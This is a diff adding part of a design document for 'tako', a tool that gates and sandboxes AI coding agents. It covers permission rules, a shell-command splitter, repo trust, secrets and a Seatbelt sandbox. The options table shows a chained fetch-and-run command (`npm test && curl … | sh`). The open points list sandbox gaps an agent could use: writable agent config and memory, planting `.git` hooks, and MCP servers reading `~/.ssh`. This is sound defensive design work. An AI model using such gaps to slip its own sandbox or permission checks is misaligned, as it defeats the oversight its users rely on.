+| A profile has no `deny` field                     | The mode picker: "No deny rules reach Codex in Auto review"                                                                         |
+
+## Options
+
+| Option                                                                   | Verdict                                                                                                         |
+| ------------------------------------------------------------------------ | --------------------------------------------------------------------------------------------------------------- |
+| **Split shell commands, and give up to "not covered" on what's unclear** | **Chosen.** A prefix match on the whole line lets `npm test && curl … \| sh` through. Same rules as Claude Code |
+| Match `run` rules on the whole command line                              | No: one allowed prefix allows anything after `&&`                                                               |
+| A full shell parser crate                                                | No: a bigger attack surface, and it still can't know what `eval` or `xargs` runs `[AI INFERRED]`                |
+| **A `requests` field in the profile, with JSON Pointers**                | **Chosen.** Reads any agent's `rawInput` with no agent names in code. A new agent is a profile line             |
+| Read `title` as the command                                              | No: Codex's title is a summary, not the command. A title is for people                                          |
+| Only ACP's own fields                                                    | No: `run`, `fetch`, and `mcp` rules would never match. `run(npm test *)` would still ask                        |
+| **tako's own buttons on a prompt. The agent gets `allow_once`**          | **Chosen.** ADR 0013: "always" lives in tako, so it holds on every agent                                        |
+| Pass the agent's `allow_always`                                          | No: the rule would live in the agent, out of tako's list                                                        |
+| **Shipped deny rules as their own scope**                                | **Chosen** for now. A new `permissions` key in your file can't drop them by accident. See [Open](#open)         |
+| **A copy of each trusted file, for the diff**                            | **Chosen.** A real line diff, even for files git doesn't track. The files are small                             |
+| Hashes only                                                              | No: tako could say what changed, not how                                                                        |
+| The diff from git, at the commit you trusted                             | No: misses changes that aren't committed, and a branch switch confuses it                                       |
+| **Fall back on two clear signs only**                                    | **Chosen.** A broken profile fails loudly instead of running with less                                          |
+| Fall back on any early exit                                              | No: a bug in tako's profile would quietly drop every bot to the agent's sandbox                                 |
+| **Paths as `-D` parameters**                                             | **Chosen.** A path with `"` or `)` can't change the profile                                                     |
+| Paths written into the profile text                                      | No: needs escaping for Seatbelt's syntax. One mistake opens a hole                                              |
+
+## Checks
+
+- **Speed:**
+    - The gate compiles rules once per arm and per change. One decision is a few `GlobSet` and word-tree lookups: well under 1 ms `[AI INFERRED]`. The unit tests time it with 500 rules.
+    - Trust hashing runs after `session.open` returns, on a blocking thread, so the 100 ms target holds. Config files are small.
+    - `check` runs `sandbox-exec` once per `takod` start, not per bot.
+- **Security and privacy:**
+    - **Fail closed.** An unknown request, a command the splitter gives up on, a broken deny rule, and an untrusted repo all lead to asking or refusing, never to allowing.
+    - **Deny holds across scopes.** No repo, bot, or arm rule can lift a shipped or global deny rule.
+    - **Secrets.** Filled values exist only in memory and in `session/new`. A repo file can't name a Keychain item.
+    - **Trust is per byte.** Any change, even a space, asks again. The digest in `repo_trust.set` stops a change slipped in while the prompt is open.
+    - **Sandbox files.** The profile and `deny` files sit where the bot can't write. Paths go in as parameters.
+    - **What leaves your Mac:** nothing new.
+    - **Known gaps:** host rules in tako's sandbox, agent config a bot can still write, and Codex's MCP servers. See [Open](#open).
+- **Tests,** at the levels in [TDD 0004](0004-tests.md#levels):
+    - **Unit, rules:** table tests for every rule type, bad rules, and the path bases. Scope merge: a repo allow can't lift a global deny. Every row of the [shell table](#shell-commands), plus wrappers, quotes, and each construct the splitter gives up on.
+    - **Unit, requests:** JSON fixtures of real requests from both shipped adapters, read through their `requests`. A request with no match is unknown.
+    - **Unit, gate:** each mode, for a session and a bot. Option IDs by `kind`, with and without `reject_once`. A bot never gets `Ask`. A refusal names its rule.
+    - **Unit, trust:** hashes, the digest, each state, a symlink out of the repo, a file over 1 MiB, the diff.
+    - **Unit, Keychain values:** `fill` with the [memory secret store](0004-tests.md#memory-secret-store): global file, repo file, a symlink from the home to a repo, a missing secret.
+    - **Unit, sandbox:** the policy for a Claude Code bot and a `use_own` bot. The rendered profile against a golden file. A path with `"`, `)`, and `.` stays a parameter.
+    - **Socket:** the [fake agent](0004-tests.md#fake-agent) sends `ask_permission` with `kind: execute` and `rawInput.command`, through a fake profile with `requests`. `npm test` gets `allow_once` with no `permission.asked`. `git push` gets `reject_once`. `cargo fmt` gets `permission.asked`. **Always allow** writes the rule to `settings.yaml` and to `.tako/permissions.yaml` in a temp repo. A temp repo with a stdio server: `session/new` holds no servers until `repo_trust.set`. A changed file sends `repo_trust.asked` with a diff.
+    - **The fake agent needs** an `expect: session/new` that checks `mcpServers` and `_meta`, and an `ask_permission` with its own `options`. Add each when its test comes.
+    - **Real Mac,** as ignored tests in `make test-mac`: `sandbox-exec` with the rendered profile on a temp home: a read of a fake `~/.ssh` fails, a write outside the worktree fails, `sandbox_apply` inside a second sandbox gives the fallback. These need a Mac outside any other sandbox, so they don't run from an agent ([ADR 0014](../adrs/0014-trust-sandbox.md#release-check)).
+    - **Real agents:** `make test-agents` adds one deny rule through `deny` in Full access on Claude Code, and one request answered from rules on each shipped agent. ADR 0014's release check covers each profile in tako's sandbox.
+
+## Plan
+
+Each step ships on its own and leaves tako working.
+
+1. **Rules.** Parse, compile, and merge the global and shipped scopes. The shell splitter. `permission_rule.list` and `tako check` for rules. The gate doesn't use them yet.
+2. **Gate from rules.** The request reader with ACP's own fields, then the profile's `requests`, with the values for both shipped profiles. The gate answers from rules in every mode. Until here, every prompt went to you.
+3. **Always allow.** tako's buttons in the app, `permission_rule.add` and `remove` for the global scope, and the gate run again on open requests.
+4. **Deny hand-off.** The expanded deny list in the start plan, and the warnings on the mode picker.
+5. **Repo trust.** Hashes, `trust.yaml`, `trusted/`, the prompt, the diff, and the watcher. Repo rules, MCP servers, arms, and loops turn on only after trust. Repo scope for **Always allow**.
+6. **Keychain values.** `fill` before each agent session start, and the server row errors.
+7. **Bots: unattended answer.** `unattended`, the refusal list, and the bot scope. Needs the bot runner.
+8. **Sandbox.** The `Sandbox` trait, the Seatbelt backend, `check`, `sandbox.check`, the policy, the wrap, and the fallback. Needs the bot runner.
+9. **`use_own` bots.** No wrap, the agent's sandbox on, and every request through the gate.
+
+The steps after this TDD's Open points are decided, like a network proxy, get their own plan.
+
+## Open
+
+From [ADR 0014's spike](../adrs/0014-trust-sandbox.md#open), each with options and a recommendation:
+
+1. **Host rules in tako's sandbox.** Seatbelt can't deny one host, so a bot's `fetch()` deny rule doesn't hold for its shell commands, and `sandbox.bot.network` has no effect.
+    - **A. Accept and warn.** A bot with a `fetch()` deny rule shows "Host rules hold only for the agent's web tool". No new code.
+    - **B. A local proxy, like Claude Code's.** `takod` runs an HTTP and SOCKS proxy per bot on `localhost`. The profile denies `network-outbound` except that port and tako's MCP server port. tako sets `HTTPS_PROXY`, `HTTP_PROXY`, and `ALL_PROXY`. The proxy checks each host against the bot's `fetch()` rules and `sandbox.bot.network`. A program that ignores the variables can't connect at all, which fails closed. Costs: a proxy in `takod`, and agents whose runtime ignores the variables break. Node's built-in `fetch` needs `NODE_USE_ENV_PROXY=1` `[AI INFERRED]`.
+    - **C. An allow list of IP addresses.** No: hosts change their addresses, and a CDN shares one with many hosts.
+    - **Recommendation: A now, B next.** B needs a new ADR for the proxy, then a spike on both shipped agents. This TDD doesn't write that ADR.
+2. **Agent config a bot can still change.** `~/.claude.json` must stay writable, but holds Claude Code's user MCP servers. Memory files in `~/.claude/projects` are writable, and your own sessions load them. The third block of ADR 0014's profile names Claude Code's paths in tako's code.
+    - **A. A profile field, `sandbox.bot.protect`.** Paths denied for writes after `writes`, so the list lives in the profile, not in code. For memory: allow writes only to the bot's own project folder, whose name comes from the worktree path. Claude Code's folder name rule is `[AI INFERRED]`, so a spike checks it.
+    - **B. A check after each run.** The profile names files and JSON keys to watch, like `~/.claude.json` at `/mcpServers`. `takod` compares them before and after each bot run. On a change, it pauses the bot and shows you the diff. It never writes the file back: tako doesn't write agent folders.
+    - **C. A config folder per bot,** like `CLAUDE_CONFIG_DIR`. No: the agent would likely sign in again, per bot, which breaks bot logins ([ADR 0014](../adrs/0014-trust-sandbox.md#bot-logins)) `[AI INFERRED]`.
+    - **Recommendation: A and B.** Both change ADR 0003's profile schema, so ADR 0003 needs an update first.
+3. **Commits in a bot's worktree.** Writes only to the worktree make `git commit` fail. Allowing the repo's `.git` lets a bot move any branch, like `main`, and plant files that run later outside the sandbox.
+    - **A. `takod` commits.** The bot leaves its changes. When its run ends, `takod` commits them on the bot's `tako/<bot>/…` branch, outside the sandbox, with a message from the bot's report. Bots get the shipped deny rule `run(git commit *)`, so the agent is told no instead of failing. The profile stays as it is.
+    - **B. Allow the repo's `.git`, except `hooks/` and `config`.** The spike made a commit work this way. Also deny `refs/heads/` except the bot's own branch. Fragile: git writes many paths, like `packed-refs` and logs.
+    - **C. A separate clone per bot,** with `git clone --shared`. Its own `.git` lives inside its folder, so it can't touch your branches. `takod` fetches its branch back. This changes TDD 0005's worktrees for bots.
+    - **Recommendation: A.** It's the smallest hole and matches "Only `takod` pushes". Whether arms in a session commit is a separate question for the sessions work.
+4. **Codex MCP servers can read `~/.ssh`.** Under `use_own`, Codex's sandbox covers only its commands. Its stdio MCP servers run outside it.
+    - **A. Accept, as ADR 0014 does today.**
+    - **B. Wrap each stdio MCP server tako sends.** For a `use_own` bot, tako changes each stdio server's command to `sandbox-exec` with a small profile: no reads of `hidden`, writes only to the bot's temp, network open. Codex starts the server outside its own sandbox, so the two don't nest `[AI INFERRED]`. Servers from Codex's own config stay outside, and the bot shows that.
+    - **C. Run Codex bots in tako's sandbox in `agent-full-access`.** No: the spike showed no rule holds there.
+    - **Recommendation: B.** The release check adds one step: a `use_own` bot's MCP server is refused `~/.ssh`.
+
+Raised by this design:
+
+5. **The `requests` field.** It changes ADR 0003's profile schema. **Recommendation:** add it as designed above, and update ADR 0003 and the shipped profiles first. Without it, `run`, `fetch`, and `mcp` rules never match, and #27's goals fail.
+6. **Deny rules in every mode.** ADR 0013 passes deny rules through `deny` only in Auto review and Full access. But a mode switch mid-session can't add them, since `session/new` takes them once. And in Ask and Accept edits, Claude Code reads files in its working folders and runs read-only commands without asking, so `read(.env)` never reaches the gate.
+    - **A. Pass them in every mode** when the profile has `deny`. The gate still applies them to every request it sees.
+    - **B. Only in Auto review and Full access,** as ADR 0013 says. A switch to those modes starts the agent again.
+    - **Recommendation: A.** It adds to ADR 0013's step 1, so ADR 0013 needs one line changed.
+7. **Shipped deny rules.** ADR 0014 says tako ships them "in the global rules". As their own scope, you can't remove one.
+    - **A. Their own scope, plus `permissions.drop` in `settings.yaml`.** You list a shipped rule there to turn it off. Only the global file can. **Recommendation.**
+    - **B. Write them into `settings.yaml` at first run.** You edit them like any rule. But tako never writes a full settings file ([TDD 0003](0003-storage.md#first-run)), and a new shipped rule wouldn't reach you.
+8. **The agent's own trust in an untrusted repo** (#28). `codex-acp` loads `.codex/config.toml` before you trust the repo. Other agents have their own flags.
+    - **A. Use the profile's `isolate` in an untrusted repo.** No new field. But `isolate` also drops your own user settings, like Claude Code's `settingSources: []`.
+    - **B. A new profile field, `untrusted`,** in the `meta`, `args`, or `env` form, sent only in an untrusted repo. Kiro's `--workspace-trust=untrusted` and Gemini CLI's trust variable fit here. Codex has none yet, so tako warns.
+    - **Recommendation: B.** It changes ADR 0003's schema.
+9. **A bot whose profile has no `sandbox` field,** like OpenCode, has no layer 1 to fall back to.
+    - **A. Refuse to start the bot,** with "tako's sandbox isn't available, and OpenCode has none of its own". **Recommendation.**
+    - **B. Run it with your rules only,** and show "No sandbox". No: ADR 0014 promises a sandbox for every bot.
+10. **Sandbox tests in CI.** GitHub's `macos-15` runner isn't inside another sandbox, so `sandbox-exec` may work there `[AI INFERRED]`. **Recommendation:** try it in CI once. If it works, move the `make test-mac` sandbox tests into CI.
+
+## Sources
+
+Read on 2026-12-19.
+
+- ACP schema 1.25.0, `RequestPermissionRequest`, `ToolCallUpdate`, `ToolKind`, `PermissionOptionKind`: https://docs.rs/agent-client-protocol-schema/1.25.0
+- claude-agent-acp v0.118.1, `src/permissions/presentation.ts` and `src/tool-calls/renderer.ts`: what a permission request holds: https://github.com/agentclientprotocol/claude-agent-acp/tree/v0.118.1
+- codex-acp v2.16.1, `src/tool-calls/reporters/CommandReporter.ts`, `McpToolReporter.ts`, and `src/app-server/v2/CommandExecutionRequestApprovalParams.ts`: https://github.com/agentclientprotocol/codex-acp/tree/v2.16.1
+- Claude Code permissions: compound commands, wrappers, deny then ask then allow, what Manual mode asks about: https://code.claude.com/docs/en/permissions
+- Claude Code Bash sandboxing: what runs outside the sandbox: https://code.claude.com/docs/en/sandboxing
+- Claude Code sandboxing reference: the network proxy, git data written inside the sandbox: https://code.claude.com/docs/en/sandbox-reference
+- Anthropic sandbox runtime, the proxy outside Seatbelt: https://github.com/anthropics/sandbox-runtime
+- `globset`: https://docs.rs/globset
+- JSON Pointer, RFC 6901: https://www.rfc-editor.org/rfc/rfc6901
+- The sandbox spike and its open points: [ADR 0014 › Spike results](../adrs/0014-trust-sandbox.md#spike-results)
+- The fake agent: [TDD 0004 › Fake agent](0004-tests.md#fake-agent), and `crates/testkit/src/fake_agent/`
